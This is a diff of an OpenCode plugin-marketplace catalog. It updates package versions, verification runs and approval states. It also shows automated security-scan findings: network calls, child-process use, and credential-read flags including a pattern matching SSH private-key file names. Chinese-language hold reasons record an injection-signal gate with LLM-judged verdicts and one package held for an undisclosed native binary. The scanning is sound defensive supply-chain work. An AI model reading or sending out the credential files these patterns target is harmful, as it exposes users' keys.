-            "network-call:package/skills/ux-audit/scripts/bot-signin.ts — L72: const res = await fetch(`${supabaseUrl}/auth/v1/token?grant_type=password`, {",
-            "child-process:package/scripts/generate-c4-from-components.ts — L25: import { spawnSync } from \"node:child_process\";",
-            "child-process:package/scripts/harness-discovery-smoke.ts — L37: import { execFileSync, spawn, spawnSync } from \"child_process\";",
-            "child-process:package/scripts/harness-parity-census.ts — L24: import { execFileSync } from \"child_process\";",
-            "child-process:package/lib/harness-parity.ts — L29: import { execFileSync } from \"child_process\";",
-            "child-process:package/opencode/plugin.ts — L52: import { spawnSync } from \"node:child_process\";",
-            "literal-ip:package/lib/pr-merge-poll.ts — L36: …`fetch-error:` carries — the fence's `gh_err_line` cut, `${e:0:200}`. */",
-            "child-process:package/skills/frontend-anti-slop/scripts/tier1-scan.ts — L48: // Use Bun.spawnSync (no shell expansion, argv-array form — no command-injection"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N."
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "structure",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T15:35:09.358Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48581869690/job/149278013311",
-          "integrity": "sha512-om9LD2NmP7uXscQZjdw6wjZhH+F4zE/8HmNZoi0ANj/hVyUjGd27JK1R1uOfjKdeROLm05cXGCIjwZlXkL9IGA==",
-          "harnessGen": 6
-        },
-        "features": [],
-        "compat": {},
-        "contains": [
-          "skill"
-        ],
-        "integrity": "sha512-om9LD2NmP7uXscQZjdw6wjZhH+F4zE/8HmNZoi0ANj/hVyUjGd27JK1R1uOfjKdeROLm05cXGCIjwZlXkL9IGA==",
-        "publishedAt": "2026-12-10T14:41:25.749Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-10T15:05:16.119Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "JimLiu/baocut",
@@ -230681,12 +230471,12 @@
           "status": "failed",
           "level": "interactive",
           "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T15:47:29.687Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48584460158/job/149287446105",
+          "verifiedAt": "2026-12-10T15:52:49.382Z",
+          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48585281827/job/149290619331",
           "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/opencode-dev-framework-1.19.0.log",
           "logExcerpt": "plugin half passed (interactive); skill payload failed:\nclient install simulation failed: no loadable skill in tarball (no SKILL.md found)",
           "integrity": "sha512-jX/TmrmGeMFw6TyM+tl71rKD94RVDVgZBuibm5EI/vSgOBaD7LHZF+gckPlqQOFkdzqkDSJIwEeJpuRPQZG+DQ==",
-          "retries": 2,
+          "retries": 3,
           "harnessGen": 6
         },
         "features": [
@@ -234298,7 +234088,8 @@
         "engines": "node >=22",
         "peer": "@opencode/plugin@^2.0.6, @opencode-ai/plugin@^1.18.29"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.681 ≥ 0.662，块 content:dist/openclaw/cc-safety-net/package.json）；LLM 判 pass：该包为安全拦截插件，所有扫描命中均为其自身规则定义与正常的 CLI 自检/版本检查（fetch 仅访问 npm registry 且失败返回 null），无任何凭证外发、shell 注入或恶意网络调用的正面对证据。"
     },
     {
       "name": "open-grok-build",
@@ -257315,7 +257106,7 @@
         ],
         "integrity": "sha512-n6aqyA7aUF8oTkHQxt7SJZCtUPIvKwP70bB7qsPisnnJgZW0zmYJmhMfa26BA6WI3UOV53YFJOahGsZ1gz0mHQ==",
         "publishedAt": "2026-12-10T13:40:33.937Z",
-        "reason": "awaiting-review",
+        "reason": "L0.5 命中注入信号（score 0.861 ≥ 0.662，块 manifest）；LLM 判 pass：两个扫描发现（向用户自身 provider 的 /chat/completions 端点发送 effort 探测请求、以及仅 import child_process）都对应插件「探测 provider 实际支持的 reasoning effort 档位」的声明功能，未见密钥被发往无关目的地址、或攻击者输入进入 shell 的证据。",
         "heldAt": "2026-12-10T15:05:16.119Z"
       }
     },
@@ -278958,7 +278749,8 @@
         "engines": "opencode >=2.0.27 <3",
         "peer": "@opencode/plugin@>=2.0.27 <3"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：README 声称「无需额外安装、无需后台服务/broker 命令」，但实际依赖 13.9MB 的未审查原生 ELF 二进制（vendor/browser-mcp）作为 MCP 服务器并拥有自己的 CDP 套接字与浏览器档案——文档刻意隐瞒该二进制行的存在，与「完整设置」的声明矛盾。"
     },
     {
       "name": "@mirsella/computer-use-mcp",
@@ -340242,7 +340034,8 @@
         "engines": "node >=24",
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.8.1, @opentui/solid@>=0.8.1"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.758 ≥ 0.662，块 flagctx:src/quota/service.ts）；LLM 判 pass：唯一被标记的网络调用把用户已配置的 auth.access/auth.key 发送到用户自己的 auth.server 与 OpenCode 用量/状态 API，属于调用提供商自身 API 查看配额，而非将凭证发送给无关目的地址，且 manifest 描述与代码一致。"
     },
     {
       "name": "opencode-usage-desktop",
@@ -344841,7 +344634,7 @@
         "id": "@osovv/vv-opencode",
         "repo": "osovv/vv-opencode",
         "repoId": 1202699408,
-        "version": "2.14.0"
+        "version": "2.14.1"
       },
       "description": {
         "en": "An opinionated agentic development layer for OpenCode — spec-first when it matters, review-driven execution, portable model roles, safer tools, and long-run safety."
@@ -344864,9 +344657,9 @@
         "latest": "2.14.1"
       },
       "firstSeenAt": "2026-11-01T21:11:48.277Z",
-      "latestVersion": "2.14.0",
-      "publishedAt": "2026-12-09T21:16:11.454Z",
-      "integrity": "sha512-NKD2W2fAxYYT/UviEaiCjrbQccJWyJe0TnZP0r7TSZYiTFtETBafaLsk+jZbBwF2A/ZE35yokIEKnAevOL9F1Q==",
+      "latestVersion": "2.14.1",
+      "publishedAt": "2026-12-10T13:48:23.739Z",
+      "integrity": "sha512-YasedzVqAxBTm/xeCoEwGpGayPYUY/laA0QWHxDCE9ei7419iKBYZxyYUURzDpqy6+DeKCTwXyRPuc386joGxA==",
       "metrics": {
         "stars": 18,
         "npmDownloads30d": null,
@@ -344875,7 +344668,7 @@
         "checkedAt": "2026-12-10T15:05:16.119Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-09T22:44:48.383Z",
+        "scannedAt": "2026-12-10T15:05:16.119Z",
         "rulesetVersion": "r14",
         "findings": [
           "network-call:package/dist/plugins/telegram/bot-api.js — L137: const response = await fetch(`${apiRoot}/bot${options.token}/${method}`, {",
@@ -344900,66 +344693,16 @@
         "status": "verified",
         "level": "interactive",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T05:28:56.682Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48479685584/job/148924209115",
-        "integrity": "sha512-NKD2W2fAxYYT/UviEaiCjrbQccJWyJe0TnZP0r7TSZYiTFtETBafaLsk+jZbBwF2A/ZE35yokIEKnAevOL9F1Q==",
+        "verifiedAt": "2026-12-10T15:35:10.983Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48581869690/job/149278013311",
+        "integrity": "sha512-YasedzVqAxBTm/xeCoEwGpGayPYUY/laA0QWHxDCE9ei7419iKBYZxyYUURzDpqy6+DeKCTwXyRPuc386joGxA==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "bun >=1.3.8; opencode >=2.0.18 <3.0.0",
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.12, @opentui/solid@>=0.5.12"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "2.14.1",
-        "capabilities": {
-          "scannedAt": "2026-12-10T15:05:16.119Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "network-call:package/dist/plugins/telegram/bot-api.js — L137: const response = await fetch(`${apiRoot}/bot${options.token}/${method}`, {",
-            "child-process:package/dist/plugins/web-tools/config.js — L138: const proc = Bun.spawnSync(cmd, { cwd, stdout: \"ignore\", stderr: \"ignore\" });",
-            "child-process:package/dist/lib/opencode/inspection.js — L101: const subprocess = Bun.spawn({",
-            "child-process:package/dist/commands/launch.js — L87: return options.spawn(plan);",
-            "network-call:package/dist/tui/policy.js — L88: const policy = await fetch(selection);",
-            "network-call:package/dist/lib/systemone.js — L60: const response = await fetch(request.url, {",
-            "network-call:package/dist/commands/telegram-status.js — L128: response = await fetch(`${base}/bot${token}/getMe`, { signal: controller.signal });",
-            "network-call:package/dist/commands/upgrade.js — L239: const response = await fetch(url, {",
-            "child-process:package/dist/commands/upgrade.js — L327: const proc = Bun.spawn({",
-            "pack-script:package/package.json — L102: \"prepublishOnly\": \"bun run build\",",
-            "prepare-script:package/package.json — L120: \"prepare\": \"lefthook install --force\""
-          ],
-          "redFlags": [
-            "prepare-script:package/package.json — L120: \"prepare\": \"lefthook install --force\""
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "interactive",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T15:35:10.983Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48581869690/job/149278013311",
-          "integrity": "sha512-YasedzVqAxBTm/xeCoEwGpGayPYUY/laA0QWHxDCE9ei7419iKBYZxyYUURzDpqy6+DeKCTwXyRPuc386joGxA==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server",
-          "tui"
-        ],
-        "compat": {
-          "engines": "bun >=1.3.8; opencode >=2.0.18 <3.0.0",
-          "peer": "solid-js@>=1.9.0, @opentui/core@>=0.5.12, @opentui/solid@>=0.5.12"
-        },
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-YasedzVqAxBTm/xeCoEwGpGayPYUY/laA0QWHxDCE9ei7419iKBYZxyYUURzDpqy6+DeKCTwXyRPuc386joGxA==",
-        "publishedAt": "2026-12-10T13:48:23.739Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-10T15:05:16.119Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "ostacky",
@@ -440362,12 +440105,12 @@
         "status": "failed",
         "level": "structure",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T15:47:25.430Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48584460158/job/149287446105",
+        "verifiedAt": "2026-12-10T15:52:45.080Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48585281827/job/149290619331",
         "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/vTuanpham_dotfiles-with-agency-c6c1fc77467f.log",
         "logExcerpt": "client install simulation failed: no loadable skill in tarball (no SKILL.md found)",
         "integrity": "c6c1fc77467f8da73d3a25a5a26e063124658ed7",
-        "retries": 2,
+        "retries": 3,
         "harnessGen": 6
       },
       "compat": {},
